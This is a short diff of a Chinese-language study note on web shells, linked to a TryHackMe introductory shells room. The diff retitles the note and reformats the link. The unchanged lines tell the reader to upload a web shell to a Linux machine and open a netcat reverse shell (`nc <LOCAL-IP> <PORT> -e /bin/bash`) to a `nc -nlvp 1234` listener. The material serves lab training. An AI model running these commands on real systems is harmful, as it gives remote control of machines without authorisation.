@@ -1,6 +1,6 @@
-### webshell
+# Web Shell
 
-#### 本文相关的TryHackMe实验房间链接：https://tryhackme.com/room/introtoshells
+相关课程 · [TryHackMe](https://tryhackme.com/room/introtoshells)
 1. 尝试将 Webshel​​l 上传到Linux机器，然后使用以下命令：`nc <LOCAL-IP> <PORT> -e /bin/bash`将反向 shell 发送回您自己计算机上等待的侦听器。
 
   - `nc -nlvp 1234`
